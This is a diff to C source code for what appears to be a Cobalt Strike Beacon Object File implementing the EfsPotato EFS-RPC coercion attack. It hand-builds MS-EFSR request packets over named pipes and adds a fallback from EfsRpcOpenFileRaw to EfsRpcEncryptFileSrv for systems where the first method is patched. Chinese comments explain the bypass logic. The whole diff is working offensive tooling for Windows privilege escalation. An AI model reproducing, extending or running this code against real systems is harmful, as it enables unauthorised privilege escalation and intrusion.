@@ -195,39 +195,49 @@ static BOOL TriggerEfs(void)
             continue;
         }
 
-        /* ---- 2) REQUEST: EfsRpcOpenFileRaw(handle, FileName, Flags) ---- */
-        BYTE req[600];
-        int q = 16;
-        int stubStart = 24;                            /* 16 hdr + alloc_hint(4) + ctx(2) + opnum(2) */
-        int s = stubStart;
-        Put32(req + s, 0x00020000); s += 4;            /* 唯一指针 referent id */
-        Put32(req + s, (unsigned int)(uncChars + 1)); s += 4;   /* max_count（含结尾 0） */
-        Put32(req + s, 0); s += 4;                              /* offset */
-        Put32(req + s, (unsigned int)uncChars); s += 4;         /* actual_count */
-        for (int k = 0; k < uncChars; k++) { req[s++] = (BYTE)unc[k]; req[s++] = 0; }
-        req[s++] = 0; req[s++] = 0;                    /* 结尾 NUL */
-        while ((s - stubStart) & 3) req[s++] = 0;      /* 4 字节对齐 */
-        Put32(req + s, 1); s += 4;                     /* Flags = 1 */
+        /* ---- 2) REQUEST ---- */
+        /* EfsPotato 两条方法：
+             ① opnum 0 = EfsRpcOpenFileRaw(FileName, Flags)   —— 老系统（Win7/2008R2）与多数环境可用
+             ② opnum 1 = EfsRpcEncryptFileSrv(FileName)       —— 新系统在 ① 被补丁/拒绝时的替代
+           先发 ①；若返回非 0，再发一次 ②。 */
+        for (int attempt = 0; attempt < 2; attempt++) {
+            unsigned short opnum = (attempt == 0) ? 0 : 1;
+            BYTE req[600];
+            int q = 16;
+            int stubStart = 24;                        /* 16 hdr + alloc_hint(4) + ctx(2) + opnum(2) */
+            int s = stubStart;
+            Put32(req + s, 0x00020000); s += 4;        /* 唯一指针 referent id */
+            Put32(req + s, (unsigned int)(uncChars + 1)); s += 4;   /* max_count（含结尾 0） */
+            Put32(req + s, 0); s += 4;                              /* offset */
+            Put32(req + s, (unsigned int)uncChars); s += 4;         /* actual_count */
+            for (int k = 0; k < uncChars; k++) { req[s++] = (BYTE)unc[k]; req[s++] = 0; }
+            req[s++] = 0; req[s++] = 0;                /* 结尾 NUL */
+            while ((s - stubStart) & 3) req[s++] = 0;  /* 4 字节对齐 */
+            if (opnum == 0) { Put32(req + s, 1); s += 4; }   /* Flags = 1（仅 OpenFileRaw 有） */
 
-        int stubLen = s - stubStart;
-        Put32(req + q, (unsigned int)stubLen); q += 4; /* alloc_hint */
-        Put16(req + q, 0); q += 2;                     /* p_cont_id */
-        Put16(req + q, 0); q += 2;                     /* opnum 0 = EfsRpcOpenFileRaw */
-        RpcHdr(req, 0 /*REQUEST*/, (unsigned int)s, 2);
+            int stubLen = s - stubStart;
+            Put32(req + q, (unsigned int)stubLen); q += 4; /* alloc_hint */
+            Put16(req + q, 0); q += 2;                     /* p_cont_id */
+            Put16(req + q, opnum); q += 2;
+            RpcHdr(req, 0 /*REQUEST*/, (unsigned int)s, (unsigned int)(2 + attempt));
 
-        if (!KERNEL32$WriteFile(h, req, (DWORD)s, &wrote, NULL) || wrote != (DWORD)s) {
-            BeaconPrintf(CALLBACK_OUTPUT, "efs: request write failed (%lu)\n", KERNEL32$GetLastError());
-            KERNEL32$CloseHandle(h);
-            continue;
-        }
-        if (KERNEL32$ReadFile(h, resp, sizeof(resp), &read, NULL) && read >= 16) {
+            if (!KERNEL32$WriteFile(h, req, (DWORD)s, &wrote, NULL) || wrote != (DWORD)s) {
+                BeaconPrintf(CALLBACK_OUTPUT, "efs: opnum=%u write failed (%lu)\n", (unsigned)opnum, KERNEL32$GetLastError());
+                break;
+            }
             unsigned int status = 0;
-            if (read >= 28) status = (unsigned int)resp[24] | ((unsigned int)resp[25] << 8)
-                                   | ((unsigned int)resp[26] << 16) | ((unsigned int)resp[27] << 24);
-            BeaconPrintf(CALLBACK_OUTPUT, "efs: %s request sent, ptype=%u status=0x%08x\n",
-                         kPipes[pi], (unsigned)resp[2], status);
-        } else {
-            BeaconPrintf(CALLBACK_OUTPUT, "efs: %s request sent (no response parse)\n", kPipes[pi]);
+            DWORD r = 0;
+            if (KERNEL32$ReadFile(h, resp, sizeof(resp), &r, NULL) && r >= 28) {
+                status = (unsigned int)resp[24] | ((unsigned int)resp[25] << 8)
+                       | ((unsigned int)resp[26] << 16) | ((unsigned int)resp[27] << 24);
+                BeaconPrintf(CALLBACK_OUTPUT, "efs: %s opnum=%u ptype=%u status=0x%08x\n",
+                             kPipes[pi], (unsigned)opnum, (unsigned)resp[2], status);
+            } else {
+                BeaconPrintf(CALLBACK_OUTPUT, "efs: %s opnum=%u sent (no response parse)\n",
+                             kPipes[pi], (unsigned)opnum);
+            }
+            if (status == 0)
+                break;                      /* 成功：不再试第二条方法 */
         }
 
         KERNEL32$CloseHandle(h);
